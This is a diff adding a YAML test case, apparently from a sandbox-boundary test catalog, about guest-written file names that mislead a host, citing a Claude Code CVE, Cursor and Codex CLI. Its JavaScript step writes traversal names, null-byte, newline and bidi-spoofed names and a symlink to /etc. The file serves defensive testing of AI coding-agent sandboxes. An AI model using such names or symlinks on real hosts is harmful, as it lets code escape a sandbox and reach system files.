@@ -1,0 +1,21 @@
+vector: File names made to mislead a host that lists the sandbox and writes the files out (separators, dot names, control and bidi characters)
+source: Claude Code CVE-2026-25725, Cursor, Codex CLI (guest-written files the host later trusts)
+catalog: [O-01]
+steps:
+  - js: |
+      import fs from "node:fs";
+      const names = ["..", ".", "a\\..\\..\\b", "a/../../b", "line\nbreak", "‮gnp.exe", " ", "nul\0byte", "x".repeat(300)];
+      try {
+        fs.mkdirSync("/workspace/names", { recursive: true });
+      } catch {}
+      for (const name of names) {
+        try {
+          fs.writeFileSync(`/workspace/names/${name}`, "x");
+        } catch {}
+      }
+      try {
+        fs.symlinkSync("../../../../etc", "/workspace/names/up");
+      } catch {}
+      console.log("done");
+  - host_list: /workspace/names
+  - host_list: /workspace/names/../names
